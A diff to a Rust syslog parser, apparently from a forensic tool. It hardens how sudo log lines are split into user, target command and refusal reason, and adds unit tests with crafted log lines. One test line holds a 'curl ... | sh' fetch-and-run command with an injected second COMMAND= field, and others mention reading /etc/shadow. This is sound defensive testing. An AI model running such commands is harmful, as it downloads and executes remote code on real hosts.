@@ -85,7 +85,7 @@ pub fn parse_syslog_file(file_path: &Path, default_computer: &str, tz: &HostTime
     };
 
     // "  ansible : TTY=unknown ; PWD=/home/ansible ; USER=root ; COMMAND=/bin/sed ..."
-    let sudo_re = match Regex::new(r"^\s*(?P<user>\S+)\s*:\s*(?:.*?;\s*)?USER=(?P<target>\S+)\s*;\s*(?:.*?;\s*)?COMMAND=(?P<cmd>.*)$") {
+    let sudo_re = match Regex::new(r"^\s*(?P<user>\S+)\s*:\s*(?:[^;]*;\s*)*?USER=(?P<target>\S+)\s*;\s*(?:[A-Z_]+=[^;]*;\s*)*?COMMAND=(?P<cmd>.*)$") {
         Ok(r) => r,
         Err(_) => return events,
     };
@@ -215,7 +215,12 @@ pub fn dumped_core(msg: &str) -> Option<(String, u32)> {
 /// Why sudo did not run the command it logs, when it did not: the line of a refusal has
 /// the same `COMMAND=` as the line of a run, and only these words in front tell them apart.
 pub fn sudo_refusal(msg: &str) -> Option<&'static str> {
-    let head = msg.split("COMMAND=").next().unwrap_or(msg);
+    // sudo writes its reason as the first field after the user, before any KEY=value: a
+    // folder named "command not allowed" in PWD= is not a reason
+    let head = msg.split_once(" : ").map(|(_, rest)| rest).unwrap_or(msg).split(';').next().unwrap_or("").trim();
+    if head.split_once('=').is_some_and(|(key, _)| !key.is_empty() && key.chars().all(|c| c.is_ascii_uppercase() || c == '_')) {
+        return None;
+    }
     if head.contains("command not allowed") {
         Some("command not allowed")
     } else if head.contains("NOT in sudoers") {
@@ -224,6 +229,10 @@ pub fn sudo_refusal(msg: &str) -> Option<&'static str> {
         Some("wrong password")
     } else if head.contains("a password is required") {
         Some("a password is required")
+    } else if head.contains("NOT authorized on") {
+        Some("user not authorized on this host")
+    } else if head.contains("must have a tty") || head.contains("no tty present") {
+        Some("no terminal")
     } else {
         None
     }
@@ -258,6 +267,17 @@ mod tests {
         assert_eq!((events[1].artifact.as_str(), events[1].processname.as_str(), events[1].pid, events[1].subject_username.as_str()), ("linux:syslog:coredump", "exploit_poc", 4567, "1000"));
         assert_eq!(events[2].commandline.as_deref(), Some("[sudo refused: user not in sudoers] /usr/bin/cat /etc/shadow"));
         assert_eq!(events[2].processname, "/usr/bin/cat");
+        // the command is the first COMMAND= after USER=, whatever the command line itself says,
+        // and a reason is sudo's first field, not a folder with its words
+        let said = |line: &str| {
+            let f = write_temp("test_sudo1", &[line]);
+            let e = parse_syslog_file(&f, "TESTHOST", &HostTimezone::utc());
+            let _ = std::fs::remove_file(&f);
+            e[0].commandline.clone().unwrap()
+        };
+        assert_eq!(said("Sep 20 03:14:00 web01 sudo: bob : TTY=pts/0 ; PWD=/tmp ; USER=root ; COMMAND=/bin/bash -c curl http://198.51.100.7/x | sh ; COMMAND=/usr/bin/id"), "/bin/bash -c curl http://198.51.100.7/x | sh ; COMMAND=/usr/bin/id");
+        assert_eq!(said("Sep 20 03:14:00 web01 sudo: bob : TTY=pts/0 ; PWD=/tmp/command not allowed ; USER=root ; COMMAND=/usr/bin/id"), "/usr/bin/id");
+        assert_eq!(said("Sep 20 03:14:00 web01 sudo: bob : user NOT authorized on host ; TTY=pts/0 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/id"), "[sudo refused: user not authorized on this host] /usr/bin/id");
         assert_eq!((events[3].subject_username.as_str(), events[3].commandline.as_deref()), ("alice", Some("/usr/bin/id -u")));
     }
 
